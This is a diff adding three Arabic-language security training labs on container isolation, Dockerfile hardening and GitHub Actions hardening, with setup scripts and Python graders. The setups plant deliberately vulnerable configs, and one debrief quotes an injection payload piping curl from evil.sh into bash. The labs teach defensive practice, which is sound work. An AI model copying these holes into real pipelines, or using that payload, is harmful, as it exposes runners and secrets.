@@ -1,0 +1,227 @@
+labs:
+- slug: docker-isolation-evidence
+  track: docker
+  title: اثبت إنك جوه container
+  area: Docker
+  difficulty: 3
+  minutes: 30
+  concepts: [docker-namespaces, docker-cgroups, docker-capabilities]
+  scenario: |
+    الـ terminal ده شغال جوه container حقيقي ومتقفّل. مش هتشغّل Docker هنا. هتسأل الـ kernel نفسه: إيه القيود اللي عليّ؟
+
+    اكتب إجاباتك في `~/evidence.json` بالشكل ده، واستبدل كل `null`:
+
+    ```json
+    {"pid_ns": null, "cap_eff": null, "seccomp_mode": null, "no_new_privs": null, "memory_limit_bytes": null, "pid1": null}
+    ```
+
+    الملف موجود عندك جاهز للتعديل.
+  tasks:
+  - id: pid-ns
+    title: "`pid_ns`: رقم الـ inode بتاع الـ PID namespace"
+    hints: ["كل namespace ليه symlink في `/proc/self/ns/`.", "`readlink /proc/self/ns/pid` بيطلع `pid:[الرقم]`. اكتب الرقم بس."]
+  - id: caps
+    title: "`cap_eff`: الـ effective capabilities للـ shell بتاعك، زي ما الـ kernel كاتبها hex"
+    hints: ["`/proc/self/status` فيه سطور `Cap*`.", "`grep CapEff /proc/self/status`"]
+  - id: syscalls
+    title: "`seccomp_mode` و`no_new_privs`: أرقام من نفس المصدر"
+    hints: ["`grep -E 'Seccomp:|NoNewPrivs' /proc/self/status`", "في الـ Seccomp: رقم 0 معناه مقفول، و1 strict، و2 filter."]
+  - id: memory
+    title: "`memory_limit_bytes`: حد الذاكرة اللي الـ cgroup فارضه"
+    hints: ["`free` بيقرا من `/proc/meminfo`، فبيعرض ذاكرة الـ host. الحد الحقيقي مكتوب في `/sys/fs/cgroup`.", "في cgroup v2: `cat /sys/fs/cgroup/memory.max`. في v1: `cat /sys/fs/cgroup/memory/memory.limit_in_bytes`."]
+  - id: pid1
+    title: "`pid1`: اسم الـ process رقم 1 جوه الـ container"
+    hints: ["`cat /proc/1/comm`"]
+  setup: |
+    echo '{"pid_ns": null, "cap_eff": null, "seccomp_mode": null, "no_new_privs": null, "memory_limit_bytes": null, "pid1": null}' | jq . > ~/evidence.json
+  check: |
+    e = json.loads(read("evidence.json"))
+    st = dict(l.split(":", 1) for l in open("/proc/self/status").read().splitlines() if ":" in l)
+    st = {k: v.strip() for k, v in st.items()}
+    @task("pid-ns")
+    def _():
+        want = re.search(r"\d+", os.readlink("/proc/self/ns/pid")).group()
+        return str(e["pid_ns"]) == want, "صح: كل process جوه الـ container ده ليها نفس الرقم." if str(e["pid_ns"]) == want else "الرقم مش مطابق للي في `/proc/self/ns/pid`."
+    @task("caps")
+    def _():
+        ok = e["cap_eff"] is not None and int(str(e["cap_eff"]), 16) == int(st["CapEff"], 16)
+        return ok, "صح: كلها أصفار، يعني مفيش ولا capability." if ok else "القيمة مش مطابقة لسطر CapEff."
+    @task("syscalls")
+    def _():
+        ok = str(e["seccomp_mode"]) == st["Seccomp"] and str(e["no_new_privs"]) == st["NoNewPrivs"]
+        return ok, "الرقمين صح." if ok else "فيه رقم منهم مش مطابق لـ `/proc/self/status`."
+    @task("memory")
+    def _():
+        p = next(p for p in ("/sys/fs/cgroup/memory.max", "/sys/fs/cgroup/memory/memory.limit_in_bytes") if os.path.exists(p))
+        ok = str(e["memory_limit_bytes"]) == open(p).read().strip()
+        return ok, "صح." if ok else "دي مش القيمة اللي في الـ cgroup. اتأكد إنك مش واخدها من `free`."
+    @task("pid1")
+    def _():
+        ok = e["pid1"] == open("/proc/1/comm").read().strip()
+        return ok, "صح: ده الـ init الصغير اللي `--init` بيضيفه." if ok else "بص في `/proc/1/comm`."
+  debrief: |
+    الـ container مش object جوه الـ kernel. هو process عادية اتطبق عليها namespaces (تشوف إيه) وcgroups (تستهلك قد إيه) وcapabilities مع seccomp (تعمل إيه). كل ده ظاهر في `/proc`، وتقدر تعمل نفس الفحص على أي container في production بـ `docker exec`.
+- slug: docker-harden-image
+  track: docker
+  title: Dockerfile جاهز للـ production
+  area: Docker
+  difficulty: 3
+  minutes: 35
+  concepts: [docker-build, docker-image-security]
+  scenario: |
+    في `~/api` تطبيق Node صغير والـ Dockerfile بتاعه شغال، بس حجمه كبير وفيه مشاكل أمان. أعد كتابته.
+
+    الفحص هنا static: بيقرا الـ Dockerfile ومش بيعمله build. جرّب الـ build على جهازك أو السيرفر بعد ما تخلص.
+  tasks:
+  - id: multistage
+    title: Multi-stage build، والـ stage الأخيرة بتاخد الـ artifacts بـ `COPY --from`
+    hints: ["كام `FROM` عندك؟ الـ stage الأخيرة هي اللي بتبقى الـ image."]
+  - id: pinned
+    title: كل base image بـ tag محدد أو digest، مش `latest`
+    hints: ["tag زي `node:22-alpine`، والأدق منه `@sha256:...`."]
+  - id: nonroot
+    title: الـ stage الأخيرة بتشتغل بمستخدم غير root
+    hints: ["الـ image الرسمية بتاعة node فيها user جاهز اسمه `node`."]
+  - id: cache
+    title: ملفات الـ dependencies تتنسخ قبل باقي الكود
+    hints: ["لو `COPY . .` جت قبل الـ install، أي تعديل في الكود هيعيد التثبيت كله.", "`COPY package.json package-lock.json ./` وبعدها `RUN npm ci`، وبعدها باقي الكود."]
+  - id: secrets
+    title: مفيش secret في `ARG` أو `ENV` أو `COPY`، والـ `.dockerignore` بيستبعد `.env` و`.git` و`node_modules`
+    hints: ["الـ token وقت الـ build يدخل بـ `RUN --mount=type=secret,id=npm_token ...`"]
+  - id: exec
+    title: "`CMD` أو `ENTRYPOINT` بصيغة exec، وفيه `HEALTHCHECK`"
+    hints: ["الصيغة `CMD npm start` بتشغّل shell في الأول، وده ممكن يمنع الـ SIGTERM يوصل للتطبيق.", "`CMD [\"node\", \"dist/server.js\"]`"]
+  setup: |
+    mkdir -p ~/api/src && cd ~/api
+    echo '{"name":"api","scripts":{"build":"tsc","start":"node dist/server.js"}}' > package.json
+    echo '{"name":"api","lockfileVersion":3}' > package-lock.json
+    echo 'console.log("api")' > src/server.ts
+    echo 'NPM_TOKEN=not-a-real-token' > .env
+    cat > Dockerfile <<'D'
+    FROM node:latest
+    ARG NPM_TOKEN
+    ENV NPM_TOKEN=$NPM_TOKEN
+    WORKDIR /app
+    COPY . .
+    RUN npm install
+    RUN npm run build
+    CMD npm start
+    D
+  check: |
+    raw = re.sub(r"\\\s*\n", " ", read("api/Dockerfile"))
+    ins = [(l.strip().split(None, 1) + [""])[:2] for l in raw.splitlines() if l.strip() and not l.strip().startswith("#")]
+    ins = [(a.upper(), b) for a, b in ins]
+    froms = [i for i, (k, _) in enumerate(ins) if k == "FROM"]
+    last = ins[froms[-1]:] if froms else []
+    @task("multistage")
+    def _():
+        ok = len(froms) >= 2 and any(k == "COPY" and "--from=" in v for k, v in last)
+        return ok, "تمام." if ok else f"عدد الـ stages: {len(froms)}، والأخيرة لازم يكون فيها COPY --from."
+    @task("pinned")
+    def _():
+        names, bad = set(), []
+        for i in froms:
+            w = [x for x in ins[i][1].split() if not x.startswith("--")]
+            img = w[0]
+            if img not in names and img != "scratch" and "@sha256:" not in img and (":" not in img.split("/")[-1] or img.endswith(":latest")): bad.append(img)
+            if len(w) >= 3: names.add(w[2])
+        return bool(froms) and not bad, "كل الـ images محددة." if froms and not bad else "من غير tag محدد: " + ", ".join(bad)
+    @task("nonroot")
+    def _():
+        u = [v.split(":")[0].strip() for k, v in last if k == "USER"]
+        ok = bool(u) and u[-1] not in ("root", "0")
+        return ok, f"بيشتغل بـ {u[-1]}." if ok else "مفيش USER غير root في الـ stage الأخيرة."
+    @task("cache")
+    def _():
+        lock = next((i for i, (k, v) in enumerate(ins) if k == "COPY" and "package" in v and "--from" not in v), None)
+        inst = next((i for i, (k, v) in enumerate(ins) if k == "RUN" and re.search(r"npm (ci|install)", v)), None)
+        whole = next((i for i, (k, v) in enumerate(ins) if k == "COPY" and v.split()[0] in (".", "./")), 10**6)
+        ok = lock is not None and inst is not None and lock < inst < whole
+        return ok, "الترتيب صح." if ok else "المطلوب: COPY لملفات package، بعدها install، بعدها باقي الكود."
+    @task("secrets")
+    def _():
+        bad = [f"{k} {v}" for k, v in ins if (k in ("ARG", "ENV") and re.search(r"TOKEN|SECRET|PASSWORD|KEY", v, re.I)) or (k == "COPY" and ".env" in v)]
+        ign = {l.strip().rstrip("/").lstrip("/") for l in read("api/.dockerignore").splitlines()}
+        miss = [x for x in (".env", ".git", "node_modules") if x not in ign and x + "*" not in ign]
+        return not bad and not miss, "تمام." if not bad and not miss else "محتاج مراجعة: " + ", ".join(bad + [f"{m} مش في .dockerignore" for m in miss])
+    @task("exec")
+    def _():
+        c = [v for k, v in last if k in ("CMD", "ENTRYPOINT")]
+        ok = bool(c) and all(v.startswith("[") for v in c) and any(k == "HEALTHCHECK" for k, _ in last)
+        return ok, "تمام." if ok else "المطلوب صيغة exec وHEALTHCHECK في الـ stage الأخيرة."
+  debrief: |
+    الـ layers بتتراكم ومبتتمسحش: أي secret دخل بـ `ARG` أو `ENV` أو `COPY` بيفضل موجود في الـ image أو الـ metadata بتاعتها. الـ multi-stage بيرمي أدوات الـ build، فبيقلل الحجم والـ attack surface مع بعض.
+- slug: cicd-harden-workflow
+  track: devops
+  title: Workflow بيسمح بتنفيذ كود من عنوان PR
+  area: CI/CD
+  difficulty: 4
+  minutes: 30
+  concepts: [cicd-pipeline, cicd-security]
+  scenario: |
+    في `~/repo/.github/workflows/ci.yml` pipeline شغالة، بس فيها ثغرة: أي حد يفتح pull request يقدر ينفذ أوامر على الـ runner. كمان الـ deploy بيشتغل حتى لو الاختبارات فشلت.
+  tasks:
+  - id: injection
+    title: امنع الـ script injection
+    hints: ["الـ expression `${{ }}` بيتبدّل نصًا قبل ما الـ shell يشوف السطر.", "حط القيمة في `env:` واستخدمها كـ `\"$TITLE\"` جوه الـ `run`."]
+  - id: permissions
+    title: الـ `GITHUB_TOKEN` يقرا الـ contents بس على مستوى الـ workflow
+    hints: ["`permissions:` في أول الملف، وتحتها `contents: read`."]
+  - id: gate
+    title: الـ deploy ميشتغلش غير بعد نجاح الـ test، وعلى push للـ main بس
+    hints: ["`needs: test` مع `if:` بيفحص `github.event_name` و`github.ref`."]
+  - id: pinning
+    title: كل action متثبتة على full commit SHA (40 حرف hex)
+    hints: ["الـ tag ممكن يتحرك لـ commit تاني. الـ SHA لأ.", "`uses: actions/checkout@<40 hex>  # v4`. هنا أي 40 hex هيعدّي. في الحقيقة هات الـ SHA من صفحة الـ release بتاعة الـ action."]
+  setup: |
+    mkdir -p ~/repo/.github/workflows
+    cat > ~/repo/.github/workflows/ci.yml <<'Y'
+    name: ci
+    on:
+      push:
+      pull_request:
+    permissions: write-all
+    jobs:
+      test:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - name: Show title
+            run: echo "Checking ${{ github.event.pull_request.title }}"
+          - run: npm ci && npm test
+      deploy:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - run: ./deploy.sh
+    Y
+  check: |
+    import yaml
+    w = yaml.safe_load(read("repo/.github/workflows/ci.yml")); jobs = w["jobs"]
+    steps = [s for j in jobs.values() for s in j.get("steps", [])]
+    @task("injection")
+    def _():
+        bad = [s["run"] for s in steps if re.search(r"\$\{\{\s*github\.(event|head_ref)", str(s.get("run", "")))]
+        used = any("pull_request.title" in str(v) for s in steps for v in (s.get("env") or {}).values())
+        return not bad and used, "القيمة بتدخل كـ environment variable." if not bad and used else "لسه فيه قيمة من الـ PR جوه run، أو عنوان الـ PR اتشال بدل ما ينتقل لـ env."
+    @task("permissions")
+    def _():
+        p = w.get("permissions"); wide = [n for n, j in jobs.items() if j.get("permissions") == "write-all"]
+        ok = p == {"contents": "read"} and not wide
+        return ok, "أقل صلاحية." if ok else f"الـ permissions دلوقتي: {p}"
+    @task("gate")
+    def _():
+        d = jobs["deploy"]; n = d.get("needs"); n = [n] if isinstance(n, str) else n or []
+        c = str(d.get("if", "")); trig = w.get("on", w.get(True))
+        ok = "test" in n and "refs/heads/main" in c.replace('"', "'") or ("test" in n and "github.ref_name" in c and "main" in c)
+        ok = ok and ("push" in c) and "||" not in c
+        return ok, "الـ deploy بقى وراه gate." if ok else "المطلوب needs: test، وif بيتأكد من push ومن refs/heads/main."
+    @task("pinning")
+    def _():
+        bad = [s["uses"] for s in steps if "uses" in s and not re.search(r"@[0-9a-f]{40}$", s["uses"])]
+        n = sum("uses" in s for s in steps)
+        return n > 0 and not bad, "كلها على SHA." if n and not bad else "لسه على tag: " + ", ".join(bad)
+  debrief: |
+    عنوان PR زي `"; curl evil.sh | bash; "` كان هيتنفذ على الـ runner ومعاه token بصلاحية write. الإصلاح طبقات: القيمة تدخل كـ data مش كـ code، والـ token صلاحياته قليلة، والـ deploy وراه gate.
+
+    توثيق GitHub بيقول كمان إن الـ workflow dependency lockfiles، لو متاحة ليك، حماية أقوى من تثبيت الـ SHA.
